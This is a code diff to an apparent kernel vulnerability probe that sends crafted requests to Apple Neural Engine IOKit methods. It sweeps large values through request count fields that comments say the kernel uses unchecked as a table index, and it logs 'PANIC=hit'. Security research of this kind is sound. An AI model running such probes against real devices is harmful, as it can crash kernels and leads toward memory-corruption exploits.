@@ -3978,8 +3978,6 @@ static void ane_req_probe(void)
         log_line("[i] anereq: p6 outbufs n=%d kr=%#x sent=%d\n", n, kr7, ++sent);
         usleep(80000);
     }
-    sum_line("anereq: phase5/6 done sent=%d", sent);
-
     // Phase 7: idx-sweep. Kernel parse func 0x8c7651c reads reqctx+0x18
     // and uses it UNCHECKED as index into db_obj+0x72770 desc table
     // (128 entries x 0xc08). reqctx+0x18 is fed by a user request field;
@@ -3996,6 +3994,7 @@ static void ane_req_probe(void)
             { 0x20, 1, "f20" },      // field_20 u64
             { 0x28, 0, "totIn" },    // total_InputBuffers (raw count)
             { 0x528,0, "totOut" },   // total_OutputBuffers
+            { 0xa28,0, "totInter" }, // total_IntermediateBuffers (only 3 ids!)
         };
         for (unsigned ci = 0; ci < sizeof(cand)/sizeof(cand[0]); ci++) {
             for (unsigned vi = 0; vi < sizeof(ivals)/sizeof(ivals[0]); vi++) {
@@ -4015,9 +4014,8 @@ static void ane_req_probe(void)
                 } else {
                     *(uint32_t *)((char *)rq + cand[ci].off) = v;
                 }
-                // for totIn/totOut keep arrays consistent-ish: if we set the
-                // count huge but arrays are zeroed, surfaceId[0..] = 0 ->
-                // still a valid send shape; kernel may index first.
+                // totIn/totOut/totInter huge but arrays zeroed -> surfaceId=0;
+                // kernel may index first anyway.
                 kern_return_t kr8 = IOConnectCallAsyncMethod(conn, 2, wake,
                     NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
                 log_line("[i] anereq: p7 %s=%#x kr=%#x sent=%d\n",
@@ -4025,8 +4023,8 @@ static void ane_req_probe(void)
                 usleep(60000);
             }
         }
-        // raw-count path: total_InputBuffers = V with only first 2 entries
-        // real, rest surfaceId=0 -> tests whether count itself is the index
+        // raw-count paths: count = V with only first entries real
+        // -> tests whether the count field itself is the desc index
         for (unsigned vi = 0; vi < sizeof(ivals)/sizeof(ivals[0]); vi++) {
             uint32_t v = ivals[vi];
             memset(rq, 0, sizeof(*rq));
@@ -4039,13 +4037,16 @@ static void ane_req_probe(void)
             rq->inputBufferSurfaceId[1] = surfIDs[1];
             rq->inputBufferSymbolIndex[0] = 0;
             rq->inputBufferSymbolIndex[1] = 1;
+            rq->total_IntermediateBuffers = v;   // only 3 id slots exist
             kern_return_t kr9 = IOConnectCallAsyncMethod(conn, 2, wake,
                 NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
-            log_line("[i] anereq: p7 rawcnt=%#x kr=%#x sent=%d\n", v, kr9, ++sent);
+            log_line("[i] anereq: p7 rawcnt in=%#x inter=%#x kr=%#x sent=%d\n",
+                     v, v, kr9, ++sent);
             usleep(60000);
         }
         sum_line("anereq: phase7 idxsweep done sent=%d - PANIC=hit", sent);
     }
+    sum_line("anereq: phase5/6 done sent=%d", sent);
     free(rq);
     IOServiceClose(conn);
     log_line("[i] anereq: done\n");
